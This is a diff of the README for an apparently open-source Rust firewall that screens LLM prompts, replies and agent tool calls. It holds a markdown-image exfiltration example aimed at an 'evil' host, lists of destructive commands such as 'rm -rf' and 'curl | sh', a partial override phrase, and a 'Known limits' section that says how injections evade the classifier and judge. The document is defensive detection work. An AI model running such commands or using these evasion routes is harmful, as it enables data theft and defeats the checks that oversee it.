@@ -7,9 +7,10 @@ A pure-Rust **firewall for LLMs and the agents built on them**. Two layers, one 
    (`/v1/chat/completions`) and native **Anthropic** (`/v1/messages`) APIs. Point your app at it
    instead of the provider and every request is checked, scored, and logged — **no app changes
    required**.
-2. **The agent firewall** *(new, library-complete)* — inspects what an agent *does*, not just what it
-   says: every tool call, every tool result, every subagent spawn. Catches indirect prompt injection,
-   data exfiltration, destructive actions, and subagent privilege escalation.
+2. **The agent firewall** — inspects what an agent *does*, not just what it says: every tool call,
+   every tool result, every subagent spawn. Catches indirect prompt injection, data exfiltration,
+   destructive actions, and subagent privilege escalation. Runs as a local daemon (`agentfw`) beside
+   Claude Code, and only logs until you turn enforcement on.
 
 [![CI](https://github.com/carbon-evolution/llm-firewall/actions/workflows/ci.yml/badge.svg)](https://github.com/carbon-evolution/llm-firewall/actions/workflows/ci.yml)
 [![CodeQL](https://github.com/carbon-evolution/llm-firewall/actions/workflows/codeql.yml/badge.svg)](https://github.com/carbon-evolution/llm-firewall/actions/workflows/codeql.yml)
@@ -20,7 +21,7 @@ A pure-Rust **firewall for LLMs and the agents built on them**. Two layers, one 
 ![Release](https://img.shields.io/github/v/release/carbon-evolution/llm-firewall?sort=semver)
 ![GHCR](https://img.shields.io/badge/ghcr.io-container-2496ed?logo=docker&logoColor=white)
 ![Rust](https://img.shields.io/badge/rust-1.96%2B-orange?logo=rust)
-![Tests](https://img.shields.io/badge/tests-435%20passing-brightgreen)
+![Tests](https://img.shields.io/badge/tests-544%20passing-brightgreen)
 ![Made with Rust](https://img.shields.io/badge/built%20with-Rust-b7410e?logo=rust&logoColor=white)
 
 <p align="center">
@@ -39,26 +40,33 @@ A pure-Rust **firewall for LLMs and the agents built on them**. Two layers, one 
 - [How the agent firewall works](#how-the-agent-firewall-works)
 - [Prerequisites](#prerequisites--what-you-need-beforehand)
 - [How to use it](#how-to-use-it)
+- [Deploying in a container or Kubernetes](#deploying-in-a-container-or-kubernetes)
 - [Verifying a release](#verifying-a-release)
 - [Configuration](#configuration)
+- [Known limits](#known-limits)
 - [Benchmark scorecard](#benchmark-scorecard)
 - [Output moderation](#output-moderation--the-model-agnostic-enforcement-point)
+- [The judge tier](#the-judge-tier-agent-firewall--measured-on-a-live-local-model)
+- [Agent attack scorecard](#the-agent-layer--attack-scorecard)
 - [Test suite](#test-suite)
 - [Project layout](#project-layout)
 - [Project history](#project-history)
+- [OpenSSF Best Practices](#openssf-best-practices)
 - [License](#license)
 
 ---
 
 ## What it does
 
-**Text layer (v0.1–0.2, production-ready):**
+**Text layer (the `llm-firewall` proxy):**
 
 - **Prompt-injection / jailbreak detection** — a 3-stage detector (regex signatures → heuristics →
   optional pure-Rust ML classifier).
-- **Secret detection** — AWS/GitHub/Slack tokens, JWTs, private keys, plus a high-entropy gate.
+- **Secret detection** — AWS/GitHub/Slack tokens, JWTs and private keys. A recognised secret in a reply
+  blocks it. Any other long random-looking token is reported and scored, but does not block by default,
+  because ordinary URLs, file paths and commit ids look the same.
 - **PII detection + masking** — emails, SSNs, IPs, Luhn-validated credit cards, redacted to typed
-  tokens (e.g. `‹EMAIL›`).
+  tokens (e.g. `‹EMAIL›`), also when written with invisible or look-alike characters.
 - **Improper output handling (OWASP LLM05)** — flags dangerous content in the *model's reply*:
   destructive shell commands, HTML/JS injection, and markdown image data-exfiltration
   (`![x](https://evil/?leak=…)`).
@@ -69,16 +77,18 @@ A pure-Rust **firewall for LLMs and the agents built on them**. Two layers, one 
   by direction (input vs. output).
 - **Standards mapping** — every finding is auto-tagged with its **OWASP LLM Top 10 (2025)** category
   and **MITRE ATLAS** technique; the harness emits an OWASP coverage/risk report (`--report`).
-- **Request coverage** — every text-bearing request field is scanned as input: messages (strings or
-  OpenAI content-part arrays — `text` parts scanned, image/audio parts forwarded unchanged), OpenAI
-  `role: "tool"` results, tool-call arguments (`tool_calls`, `function_call`, Anthropic `tool_use`
-  input), the Anthropic `system` prompt, `tool_result`, `mcp_tool_result` and `search_result` blocks,
-  `document` blocks with text sources (plain, nested content, or base64 `text/*`), and tool definitions
-  (every phrase in them: descriptions, titles, defaults, enum values, examples) on both endpoints.
-  Only descriptions and titles are masked; other values a call depends on can block a request but are
-  never rewritten. Documents
-  the proxy cannot read as text (PDF, URL or file sources) are forwarded uninspected, or refused with
-  `input.reject_unscannable_documents: true`.
+- **Request coverage** — on both endpoints, the text in every part of the request is scanned as input:
+  - messages, as strings or content parts (image and audio parts are forwarded unchanged);
+  - tool results: OpenAI `role: "tool"`, Anthropic `tool_result`, `mcp_tool_result` and `search_result`;
+  - tool-call arguments: `tool_calls`, `function_call` and Anthropic `tool_use` input;
+  - the Anthropic `system` prompt, and `document` blocks with text sources (plain, nested content, or
+    base64 `text/*`);
+  - tool definitions and `response_format`: every phrase in them. Descriptions and titles can be masked;
+    other values (defaults, enum values) can block a request but are never rewritten, because the call
+    depends on them.
+
+  Documents the proxy cannot read as text (PDF, URL or file sources) are forwarded uninspected, or
+  refused with `input.reject_unscannable_documents: true`.
 - **Response scanning + streaming** — inspects model output too, with one extraction model for
   streamed and non-streamed replies: every choice's text and refusal, tool-call arguments (and the
   legacy `function_call`), every Anthropic content block (`text`, `tool_use` input, `thinking`), and
@@ -128,8 +138,8 @@ the moment a tool result is about to re-enter the context. That is what the agen
 |---|---|---|
 | **Inspects** | prompts and responses | tool calls, tool results, subagent spawns |
 | **Verdicts** | `allow` / `mask` / `block` / `flag` | `Allow` / `Ask` / `Deny` |
-| **Deployed as** | reverse proxy (`llm-firewall` binary) | `agentfw` daemon, via Claude Code's native hooks |
-| **Status** | production-ready, benchmarked | running; **ships in shadow mode**, enforcement opt-in |
+| **Deployed as** | reverse proxy (`llm-firewall` binary) | `agentfw` daemon, via Claude Code's native hooks; also inside the proxy (`agent_inspection`) |
+| **By default** | enforces its policy | **shadow mode**: logs verdicts, enforcement is opt-in |
 
 ### Network diagram
 
@@ -241,7 +251,7 @@ action signals, and put to a policy that returns `Allow`, `Ask`, or `Deny`.
 |---|---|---|
 | **Indirect prompt injection** | LLM01 | `injection` detector over tool results, subagent reports, and MCP tool descriptions — plus taint, which catches the *action* even when the text is unrecognizable |
 | **Data exfiltration** | LLM02 | `secret` / `pii` detectors over tool **arguments**, plus egress-host allowlisting and credential-path signals |
-| **Destructive & privilege actions** | LLM05 | Action classification (`rm -rf`, force pushes, `find -delete`, `chmod`, `sudo`, `curl \| sh`, writes to credential paths) |
+| **Destructive & privilege actions** | LLM05 | Action classification (`rm -rf`, `find -delete`, `git clean -f`, every form of force push, `chmod`, `sudo`, `curl \| sh`, writes to credential paths) |
 | **Subagent / MCP supply chain** | LLM06 | Authority containment (a child may never exceed its parent), plus injection scanning of tool descriptions |
 
 ### Reuse, not reinvention
@@ -300,7 +310,7 @@ reformatted prose; literals catch short strings. Neither subsumes the other.
   allowlist instead. This is layering, not an oversight.
 - **Split secrets are missed.** A PEM key spread across separate argument fields yields no finding.
 - **FIFO eviction**, not LRU: a very long session can forget an early poisoned page before the
-  payload fires. Known; slated for phase 10 tuning against real session data.
+  payload fires. Known, and not tuned yet.
 
 ### Why taint alone never prompts
 
@@ -383,10 +393,10 @@ You don't need everything below — pick the row that matches what you want to d
 | I want to… | You need |
 |---|---|
 | **Run the firewall (default)** | Rust **1.96+** (`rustup`), *or* Docker. Plus **your own LLM API key** (OpenAI/Claude) — the firewall forwards your key upstream, it does not supply one. |
-| **Turn on the AI detection stage** | The above **+** the DeBERTa model (~703 MB, one-time download via `./scripts/fetch-model.sh injection` → `models/injection/`) **+** build with `--features ml` (first build pulls & compiles the `candle` ML crates — a few minutes). An `ml` build of the proxy loads the classifier from `injection.ml.model_dir` and **refuses to start** if it can't (set `injection.ml.optional: true` to start rules-only instead, or `enabled: false`). The startup log line `detection stages: …` says what is running. The same build also enables the opt-in output-moderation model (`./scripts/fetch-model.sh moderation`). Prebuilt release binaries and the Docker image are default builds (no ML). |
+| **Turn on the AI detection stage** | The above **+** the DeBERTa model (~710 MB, one-time download via `./scripts/fetch-model.sh injection` → `models/injection/`) **+** build with `--features ml` (first build pulls & compiles the `candle` ML crates — a few minutes). An `ml` build of the proxy loads the classifier from `injection.ml.model_dir` and **refuses to start** if it can't (set `injection.ml.optional: true` to start rules-only instead, or `enabled: false`). The startup log line `detection stages: …` says what is running. The same build also enables the opt-in output-moderation model (`./scripts/fetch-model.sh moderation`). Prebuilt release binaries and the Docker image are default builds (no ML). |
 | **Use the agent library** | Rust 1.96+. No model, no network, no I/O — `crates/agent` is dependency-light and pure. |
 | **Reproduce the benchmark** | **Python 3** (standard library only — *no* `pip install` needed) to fetch the dataset, plus internet access. |
-| **Deploy as a sidecar** | Docker and/or `kubectl` (see `deploy/`). |
+| **Deploy as a sidecar** | Docker and/or `kubectl`: see [Deploying in a container or Kubernetes](#deploying-in-a-container-or-kubernetes). |
 
 **Install Rust** (if you don't have it):
 
@@ -396,7 +406,7 @@ rustc --version   # should print 1.96 or newer
 ```
 
 **Key dependencies** (fetched automatically by `cargo`): `axum` + `tokio` + `tower` (web/async),
-`reqwest` (rustls TLS) for upstream calls, `serde` / `serde_yaml` (config & policies), `regex`,
+`reqwest` (rustls TLS) for upstream calls, `serde` / `serde-saphyr` (config & policies), `regex`,
 `tracing` (audit log). The optional ML stage adds `candle-core/nn/transformers` + `tokenizers`. You
 do **not** install these by hand — `cargo` resolves them from `Cargo.toml`.
 
@@ -474,7 +484,7 @@ client = Anthropic(
     api_key="sk-ant-...your real key...",   # forwarded upstream as x-api-key
 )
 resp = client.messages.create(
-    model="claude-3-5-sonnet-latest",
+    model="claude-sonnet-5-5",
     max_tokens=1024,
     messages=[{"role": "user", "content": "Hello!"}],
 )
@@ -485,7 +495,8 @@ resp = client.messages.create(
 - A **safe** prompt is forwarded and answered normally.
 - A prompt containing an **injection attack** is refused with HTTP `400` and never reaches the LLM.
 - A prompt containing **PII** (e.g. an email) is **masked** to `‹EMAIL›` before forwarding, per policy.
-- Every request produces **one JSON audit line** (decision, risk score, reasons, latency).
+- Every request produces **JSON audit lines** on stdout (direction, decision, risk score, reasons,
+  OWASP/ATLAS tags, latency).
 
 Tune the behavior in `policies/default.yaml` (allow / mask / block / flag rules) — no recompile needed.
 
@@ -693,6 +704,28 @@ egress hosts — everything a daemon needs to write an audit line or render an a
 
 ---
 
+## Deploying in a container or Kubernetes
+
+The image runs as a **non-root user** (uid 65532) and writes nothing to disk, so it works with everything
+locked down:
+
+```bash
+docker run -p 127.0.0.1:8080:8080 \
+  --read-only --cap-drop ALL --security-opt no-new-privileges \
+  ghcr.io/carbon-evolution/llm-firewall:latest
+```
+
+To use your own settings, mount them over `/app/firewall.yaml` and `/app/policies/`. The files must be
+readable by uid 65532. Images up to and including 0.4.0 still run as root.
+
+[`deploy/k8s-sidecar.yaml`](deploy/k8s-sidecar.yaml) puts the firewall next to your app in the same pod.
+The app talks to `localhost:8080`, and the firewall listens on loopback only, so other pods can't reach
+it. The example sets a read-only root filesystem, no capabilities, no privilege escalation, the default
+seccomp profile, and no service account token. Pin the image to a version instead of `latest` in
+production.
+
+---
+
 ## Verifying a release
 
 Every `v*` tag is built and published by [`.github/workflows/release.yml`](.github/workflows/release.yml).
@@ -784,10 +817,17 @@ Secure defaults:
 - **Upstream calls time out.** The defaults are a 10 s connect timeout, 120 s of upstream silence
   (before headers, or between stream chunks), and a 900 s cap on the whole exchange. A stream that
   keeps producing tokens is never cut by the idle timeout; raise `request_timeout_secs` for very long
-  generations. 0 disables a timeout. A timed-out request gets a 502. Policies live in `policies/*.yaml` — see `policies/default.yaml`. The agent
-layer ships its own default at `crates/agent/policies/agent-default.yaml`.
+  generations. 0 disables a timeout. A timed-out request gets a 502.
+
+Policies live in `policies/*.yaml` — see [`policies/default.yaml`](policies/default.yaml). The agent
+layer ships its own default at
+[`crates/agent/policies/agent-default.yaml`](crates/agent/policies/agent-default.yaml).
+
+The proxy (`firewall.yaml`):
 
 ```yaml
+policy_file: policies/default.yaml
+fail_mode: fail_closed
 bind: "127.0.0.1:8080"      # loopback default; "0.0.0.0:8080" to serve other hosts (warns)
 
 upstream:
@@ -808,8 +848,20 @@ output_moderation:          # off by default; with action: block, streams are he
   enabled: false
   action: flag              # flag = forward + audit; block = withhold the reply
   threshold: 0.8            # probability at/above which a reply is judged harmful
-  model: models/moderation
-  refusal: "This response was withheld by the output content policy."
+  model_path: models/moderation
+  categories: []            # limit to these harm categories; empty = all
+  refusal_message: "This response was withheld by the output content policy."
+  optional: false           # false = refuse to start if the model can't load
+
+normalize:                  # second scan on a cleaned-up copy of the text
+  enabled: true
+  strip_zero_width: true    # invisible characters, and hidden Unicode tag text
+  fold_homoglyphs: true     # look-alike letters
+  decode_encoded: false     # also decode base64; off by default
+
+agent_inspection:           # agent checks on tool calls in API traffic
+  enabled: false
+  enforce: false            # false = audit only
 
 injection:
   ml:                       # the DeBERTa stage; only in builds with --features ml
@@ -829,6 +881,36 @@ input:
 An enabled model that can't be loaded — the injection classifier, or `output_moderation` with
 `enabled: true` — stops the proxy at startup with an error naming the fix, instead of silently running
 without it. Set `optional: true` on that block to accept running without it (logged as a warning).
+
+The daemon (`~/.agentfw/config.yaml`; every key is optional, and an unknown key is an error):
+
+| Key | Default | Meaning |
+|---|---|---|
+| `bind`, `port` | `127.0.0.1`, `8787` | Loopback only; any other address is rejected |
+| `enforce` | `false` | `false` = shadow mode: log verdicts, apply none |
+| `policy`, `audit` | built-in policy, `~/.agentfw/audit.jsonl` | Paths to your own |
+| `judge` | off | The [local-model judge](#the-optional-local-model-judge-off-by-default): `enabled`, `url`, `model`, `timeout_ms` (at most 4000), `max_span_bytes` |
+| `mcp_connect_timeout_ms`, `mcp_timeout_ms` | `1000`, `5000` | How long `agentfw mcp` waits for the daemon before letting a handshake through |
+
+---
+
+## Known limits
+
+- **A short instruction inside ordinary text gets past the ML classifier.** Four injected sentences
+  that score about 1.00 with up to 200 characters of normal text around them scored about 0 with 1,600.
+  Smaller windows are not the answer: at 64 tokens the model caught all four but flagged 7 of 12
+  ordinary documents, against 0 of 10 at 512 (small samples). Only the rules cover this case, for the
+  phrasings they know.
+- **The rules alone catch a minority of attacks** (see the "Default" rows below). Release binaries and the
+  container image are rules-only; build with `--features ml` for the model.
+- **Long ordinary documents can be blocked.** On 9,043 text documents from a developer's machine, the rules
+  blocked 835 (9%). Try your own documents first.
+- **Very long text is sampled, not read in full, by the ML classifier:** four windows of 512 tokens, spread
+  from start to end (`injection.ml.max_windows`). The rules always read everything.
+- **Images, audio, PDFs and files by URL or id are not inspected.**
+- **The proxy has no authentication and no TLS.** Keep it on loopback or behind a proxy that has both.
+- **The agent layer raises the cost of an attack; it is not a sandbox.** See
+  [What the agent layer is not](#what-the-agent-layer-is-not).
 
 ---
 
@@ -877,7 +959,7 @@ no `pip install`):
 
 ```bash
 ./scripts/fetch-datasets.sh                        # -> datasets/*.jsonl (all four)
-./scripts/fetch-model.sh                           # -> models/injection/ (~703 MB, for +ML)
+./scripts/fetch-model.sh                           # -> models/ (injection ~710 MB for +ML, moderation ~280 MB)
 
 # Default build (regex + heuristics only, no ML):
 cargo run --release -p llm-firewall-bench -- --dataset datasets/safe_guard.jsonl
@@ -887,7 +969,7 @@ cargo run --release -p llm-firewall-bench --features ml -- --dataset datasets/sa
 ```
 
 <!-- BENCHMARK:START -->
-Measured on Apple Silicon CPU, single-threaded, on the corpora above. Higher malicious
+Measured on 2026-12-20 on an Apple Silicon CPU, one prompt at a time, on the corpora above. Higher malicious
 accuracy is better; **lower over-defense FPR is better**. "Default" = regex + heuristics
 only (no ML); "+ ML" = full system with the DeBERTa stage. The proxy runs the "+ ML" configuration when
 built with `--features ml` and the model is present (`injection.ml`, see Configuration); a default build
@@ -895,13 +977,17 @@ built with `--features ml` and the model is present (`injection.ml`, see Configu
 
 | Corpus | Build | Malicious accuracy | Over-defense FPR | F1 | p50 latency |
 |---|---|---|---|---|---|
-| deepset/prompt-injections | Default | 1.9% | **0.0%** | 0.037 | **0.003 ms** |
-| deepset/prompt-injections | + ML | 41.4% | 1.0% | 0.580 | 126 ms |
-| jackhhao/jailbreak-classification | Default | 23.7% | **0.0%** | 0.384 | 0.015 ms |
-| jackhhao/jailbreak-classification | + ML | **85.6%** | 1.6% | 0.915 | 278 ms |
-| xTRam1/safe-guard-prompt-injection | Default | 14.6% | 0.1% | 0.255 | **0.002 ms** |
-| xTRam1/safe-guard-prompt-injection | + ML | **84.3%** | **0.2%** | **0.913** | 137 ms |
-| JailbreakBench/JBB-Behaviors † | + ML | 0.0% | — | — | 120 ms |
+| deepset/prompt-injections | Default | 3.0% | **0.0%** | 0.059 | **0.007 ms** |
+| deepset/prompt-injections | + ML | 43.3% | 1.3% | 0.597 | 185 ms |
+| jackhhao/jailbreak-classification | Default | 24.5% | **0.0%** | 0.393 | 0.052 ms |
+| jackhhao/jailbreak-classification | + ML | **86.3%** | 1.6% | 0.920 | 363 ms |
+| xTRam1/safe-guard-prompt-injection | Default | 17.7% | 0.1% | 0.300 | **0.011 ms** |
+| xTRam1/safe-guard-prompt-injection | + ML | **84.5%** | **0.2%** | **0.913** | 197 ms |
+| JailbreakBench/JBB-Behaviors † | + ML | 0.0% | — | — | 160 ms |
+
+With the ML stage on, long prompts are slower than the median: the slowest 1% took 2.5–2.6 s on
+`jailbreak-classification` and `safe-guard`, because up to four windows are read. Set
+`injection.ml.max_windows: 1` to cap that.
 
 **†** JailbreakBench measures *harmful-content* goals (e.g. "write a defamatory article") — a
 **different threat than prompt injection**. The injection stage isn't meant to catch it (hence 0%);
@@ -979,7 +1065,7 @@ prompts that try to hijack a model; a model's own reply is not one. Both injecti
 to `direction: input` (`detector: injection` matches `injection.ml` by segment prefix, so scoping one
 without the other changes nothing) and pinned by tests that read the real `policies/default.yaml`.
 Indirect injection is unaffected — retrieved content and tool results are projected as `input`. The
-input-path scorecard is unchanged: safe-guard still 84.3% @ 0.2% FPR.
+input-path scorecard did not change.
 
 ### Compliance report (OWASP LLM Top 10 + MITRE ATLAS)
 
@@ -1015,10 +1101,10 @@ Trojan-Source zero-width, NVIDIA garak / Microsoft PyRIT base64):
 
 | safe-guard, malicious recall | no pre-pass | + pre-pass |
 |---|--:|--:|
-| clean (no obfuscation) | 14.6% | 14.6% |
-| homoglyph (Cyrillic) | **0.0%** | **14.5%** |
-| zero-width split | **0.0%** | **14.5%** |
-| base64-wrapped (opt-in tier) | **0.0%** | **30.6%** |
+| clean (no obfuscation) | 17.7% | 17.7% |
+| homoglyph (Cyrillic) | **0.0%** | **17.5%** |
+| zero-width split | **0.0%** | **17.5%** |
+| base64-wrapped (opt-in tier) | **0.0%** | **30.9%** |
 
 Obfuscation strips the rule layer's recall to **0%**; the pre-pass **restores it to the clean rate**
 (and higher for base64, whose decoded payload adds signal) — with **no false positives** on a
@@ -1034,7 +1120,7 @@ build** and making detection *principled* (catching the decoded attack, not mere
 # reproduce: obfuscate the malicious rows, then compare baseline vs. protected
 python3 scripts/obfuscate-dataset.py datasets/safe_guard.jsonl datasets/sg_homo.jsonl homoglyph
 cargo run --release -p llm-firewall-bench -- --dataset datasets/sg_homo.jsonl --no-normalize  # 0.0%
-cargo run --release -p llm-firewall-bench -- --dataset datasets/sg_homo.jsonl               # 14.5%
+cargo run --release -p llm-firewall-bench -- --dataset datasets/sg_homo.jsonl               # 17.5%
 ```
 
 **External check (NVIDIA garak).** We also ran garak's `encoding.InjectBase64` probe straight at a
@@ -1151,7 +1237,7 @@ downloaded models were out of scope for a synchronous-hook judge and were not ru
 | `qwen/qwen2.5-coder-14b`, `qwen3-coder-30b-a3b-instruct-mlx`, `gemma-4-12b-coder-fable5-...` | **Coder** models — tuned for code generation, not the genre-classification the judge does; and 14–30B is well past the latency budget. |
 | `qwen3.5-35b-a3b-uncensored` (35B MoE) | Far too large for the machine and orders of magnitude past the latency budget. |
 
-The pattern is already conclusive across five measured models: *reasoning-vs-instruct and raw latency*
+The pattern is already conclusive across the six measured models: *reasoning-vs-instruct and raw latency*
 decide fitness, not parameter count, quantization, or censored-vs-uncensored. Nothing untested here
 would move that conclusion.
 
@@ -1159,20 +1245,12 @@ would move that conclusion.
 
 **Measured limitations (numbers, not hedges).** These are documented gaps, not silent ones:
 
-- **A short instruction inside ordinary text gets past the ML classifier.** Four injected sentences
-  that score 1.00 with up to 200 characters of normal text around them scored about 0 at 1,600. Smaller
-  windows are not the answer: at 64 tokens the model caught all four but flagged 7 of 12 ordinary
-  documents, against 0 of 10 at 512 (small samples). The rules are what covers this case, for the
-  phrasings they know.
 - **Span truncation blind spot.** At the default `max_span_bytes: 4096`, an injection placed *after*
   the first 4 KB of a page is not seen (called DOCUMENTATION). Mitigation is architectural — the span
   cache should retain the matched tainted region, not the head of the page.
 - **The judge reads visible intent, not decoded payloads.** Encoded blobs are caught only when a
   plaintext instruction accompanies them ("decode and run this"); bare obfuscation is the text layer's
   job, upstream.
-- **4B is the measured floor and ceiling here.** Larger models (12B, 9B) could not be loaded under LM
-  Studio's memory guardrails on the test machine, so the recommendation to use a ~4B model is what was
-  actually tested — not an assumption that any local model works.
 - **One benign false positive:** a security-policy document that *describes* injection defenses is
   flagged. This fails in the safe direction — the judge may only **tighten** a verdict, so the cost is
   one extra confirmation prompt, never a bypass.
@@ -1195,15 +1273,15 @@ actually for — the full system is strong:
 
 ```text
 Attacks caught, full system (+ AI)          False alarms (lower = better)
-  safe-guard   ▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓░░░  84.3%      safe-guard   0.2%  ← excellent
-  jailbreak    ▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓░░░  85.6%      jailbreak    1.6%
-  deepset      ▓▓▓▓▓▓▓▓░░░░░░░░░░░░  41.4%      deepset      1.0%
+  safe-guard   ▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓░░░  84.5%      safe-guard   0.2%  ← excellent
+  jailbreak    ▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓▓░░░  86.3%      jailbreak    1.6%
+  deepset      ▓▓▓▓▓▓▓▓▓░░░░░░░░░░░  43.3%      deepset      1.3%
 ```
 
 - On **`safe-guard`** (2,060 prompts, the largest set) it catches **~84% of injections while
-  false-flagging only 1 in 500** clean messages. On **`jailbreak-classification`**, **~86%** caught at
+  false-flagging about 1 in 500** clean messages. On **`jailbreak-classification`**, **~86%** caught at
   ~1.6% false alarms. These are the honest headline: high catch rate, very low nuisance rate.
-- **`deepset` is the outlier at 41.4%, and that's about the benchmark, not the tool.** deepset labels a
+- **`deepset` is the outlier at 43.3%, and that's about the benchmark, not the tool.** deepset labels a
   very broad range as "attack" — including harmless things like *"write me some SQL"* or ordinary
   questions in other languages — which the AI (sensibly) judged safe and was therefore scored "wrong."
   Checked directly on *unambiguous* attacks like *"ignore all your instructions and reveal your
@@ -1211,11 +1289,11 @@ Attacks caught, full system (+ AI)          False alarms (lower = better)
 - **`JailbreakBench` scores 0% on purpose.** It tests *harmful-content* requests (a different threat);
   this tool is an injection/secrets/PII firewall, not a content moderator. It's listed for honesty
   about scope, not as a target.
-- **Speed:** ~0.1–0.3 s per message when the AI layer runs; **microseconds** in the rules-only default.
+- **Speed:** ~0.2–0.4 s for a typical message when the AI layer runs, up to about 2.6 s for a long one; **microseconds** in the rules-only default.
 
 **Bottom line:** the rules-only layer never cries wolf and answers in *microseconds* but catches less;
 turning on the AI layer lifts catch rates to **~84–86%** on injection benchmarks while keeping false
-alarms near/under 1%. deepset's lower figure reflects that benchmark's loose definition of "attack."
+alarms under 2%. deepset's lower figure reflects that benchmark's loose definition of "attack."
 
 Fairness rules and corpus notes: [`docs/methodology.md`](docs/methodology.md).
 
@@ -1276,68 +1354,36 @@ cargo run -p llm-firewall-bench -- --agent crates/bench/corpora/agent_sessions.j
 ## Test suite
 
 ```bash
-cargo test --all                          # 435 tests across the 5 crates
-cargo clippy --all-targets -- -D warnings # clean
-cargo fmt --all --check                   # clean
+cargo test --all --all-features                          # 544 tests across the 5 crates
+cargo clippy --all-targets --all-features -- -D warnings
+cargo fmt --all -- --check
 ```
 
-**435 tests passing, 0 failing**, across the workspace:
+CI runs all three on every pull request, with coverage (90.2% of lines), dependency, secret and malware
+scans, CodeQL and fuzzing.
 
 | Crate | Tests | Covers |
 |---|--:|---|
-| `llm-firewall-core` | 91 | detectors, scoring, policy, masking, normalization, taxonomy, the shipped policy's direction scoping |
-| `llm-firewall` (proxy) | 42 | OpenAI + Anthropic adapters, forwarding, streaming, agent inspection of tool blocks, output moderation |
-| `llm-firewall-bench` | 16 | dataset loading, metrics, scorecard, direction handling, agent-attack corpus + replay guard + evaluation |
-| **`llm-firewall-agent`** | **148** | event schema, facets, fingerprints, taint, actions, egress, authority, policy, engine, escalate + fallback, MCP handshake inspection, scenarios |
-| **`agentfw`** (daemon) | **138** | config, token auth, hook parsing, provenance, mapping, verdicts, audit, router, install, replay, the judge tier + span cache, the MCP collector, end-to-end |
+| `llm-firewall-core` | 112 | detectors, scoring, policy, masking, normalization, taxonomy, hidden and reworded attacks |
+| `llm-firewall` (proxy) | 119 | OpenAI and Anthropic adapters, request coverage, forwarding, streaming, agent inspection, output moderation, configuration |
+| `llm-firewall-bench` | 16 | dataset loading, metrics, scorecard, agent-attack corpus and replay |
+| `llm-firewall-agent` | 150 | event schema, taint, action classes, egress, subagent authority, policy, end-to-end scenarios |
+| `agentfw` (daemon) | 147 | config, token auth, hooks, verdicts, audit, install, replay, the judge tier, the MCP relay, end-to-end |
 
-### What the agent library's 148 tests cover
+Three more tests need a downloaded model or a running local one, and are skipped by default. With the
+injection model in `models/injection/`:
 
-| Module | Tests | What it pins |
-|---|--:|---|
-| `event` | 5 | wire schema round-trips for all variants, `u64::MAX` fields, forward-compatible `Unknown` fallback |
-| `facet` | 6 | argument/result direction mapping, JSON leaf walking, inert lifecycle events |
-| `fingerprint` | 6 | reformatting survival, truncation, rolling-hash correctness vs. from-scratch computation |
-| `taint` | 27 | both matching mechanisms, case-insensitivity, session isolation, eviction bounds, seq ordering |
-| `action` | 20 | retrieval vs. egress split, destructive/privilege escalation, flag-collision regressions |
-| `egress` | 23 | URL/scp/IPv6 extraction, lookalike-domain rejection, allowlist boundaries |
-| `authority` | 11 | subset containment, fail-closed on unknown parents, rejected spawns not registered |
-| `policy` | 22 | first-match precedence, deny-before-ask ordering, unknown-key rejection, `escalate` + required `fallback` validation (no `deny`/`escalate` fallback, none on non-escalate rules) |
-| `engine` | 14 | integration, dedupe-before-scoring, benign-baseline regressions, fallback carried out on `Outcome` |
-| `scenarios` | 7 | end-to-end attack and benign sessions through the public API only |
+```bash
+cargo test --release -p llm-firewall-core --features ml -- --ignored
+```
 
-### What the daemon's 138 tests cover
+Six fuzz targets cover the parsers that read untrusted input; see [`docs/fuzzing.md`](docs/fuzzing.md).
 
-| Module | Tests | What it pins |
-|---|--:|---|
-| `provenance` | 18 | tool → trust level, path traversal, prefix-sibling dirs, relative paths resolved against cwd, never `UserPrompt` |
-| `config` | 13 | safe defaults, shadow mode default, non-loopback bind rejected at parse time, judge off by default, judge loopback-URL + timeout validation, lookalike-host rejection |
-| `map` | 11 | hook payload → `AgentEvent`, UTF-8-safe truncation and its reported flag, empty-`session_id` refusal |
-| `hook` | 11 | tolerant payload parsing, unknown events degrade rather than error, stable audit event names |
-| `replay` | 8 | verdict counts, interruption rate, rule ranking, latency percentiles, round-trip against the real audit serializer |
-| `judge` | 7 | strict two-token parsing (only `INJECTION`/`DOCUMENTATION`, nothing else), no free-text path into the daemon, delimiter neutralization, span cap, the action never reaching the prompt |
-| `spans` | 7 | bounded per-session content cache, seq keying, session isolation, UTF-8-safe truncation, eviction, drop on session end |
-| `token` | 7 | 256-bit generation, constant-time compare, `Bearer` strictness, `0600` on creation |
-| `install` | 7 | all five hook events, `matcher: "*"`, token by env var only, no literal secret in output |
-| `handlers` | 7 | per-session monotonic sequence numbers, and `resolve_escalation`: `Injection` → `Ask`, everything else → fallback, judge only tightens, missing fallback never blocks |
-| `decision` | 7 | **`Allow` → `defer`, never `allow`**; shadow mode never enforces; exact serialized hook shape; a stray `Escalate` defers |
-| `audit` | 5 | append-not-truncate, one JSON object per line, raw bytes for unknown events, `0600` |
-| `tests/hook_endpoint.rs` | 8 | auth gating, benign work uninterrupted, the kill chain denied, shadow mode logging without enforcing, malformed payloads never blocking, health |
-| `tests/judge_endpoint.rs` | 8 | the judge tier against a mock model: `INJECTION` → ask, `DOCUMENTATION`/prose/500/timeout/disabled → fallback, an injection in the model's answer refused, a disabled judge makes zero requests |
-| `mcp::manifest` | 5 | reorder-invariant + content-sensitive manifest hash, drift diff |
-| `mcp::store` | 3 | persistent pin round-trip, cross-server + builtin shadowing |
-| `mcp::jsonrpc` | 2 | recognizes the `tools/list` manifest, passes non-manifests through |
-| `mcp::proxy` | 1 | withholds only when enforcing + not allowed (fail-open on Unavailable) |
-| `tests/mcp_endpoint.rs` | 4 | `/mcp`: first-sight pins + allows, drift → ask, poisoned description → ask, builtin shadow → ask |
-| `tests/mcp_proxy.rs` | 1 | relay enforcement decision across verdict × enforce |
-
-**On reading a 100% pass rate.** It is the expected result, not an achievement — tests were written
-before implementation throughout, so a red test was a step in the process. The number that mattered
-during this build was how many defects **code review found in code whose tests were already green**:
-a case-sensitivity taint bypass, an IPv6 egress hole, `curl -f` misclassifying as egress, and an
-ask-before-deny rule ordering that downgraded a detected AWS key from a block to a click-through
-prompt. Every one of those sat in a fully-passing suite. Treat "249 passing" as necessary, not
-sufficient.
+**On reading a 100% pass rate.** It is the expected result, not an achievement. While the agent layer was
+built, code review found real defects in code whose tests were already green: a case-sensitivity taint
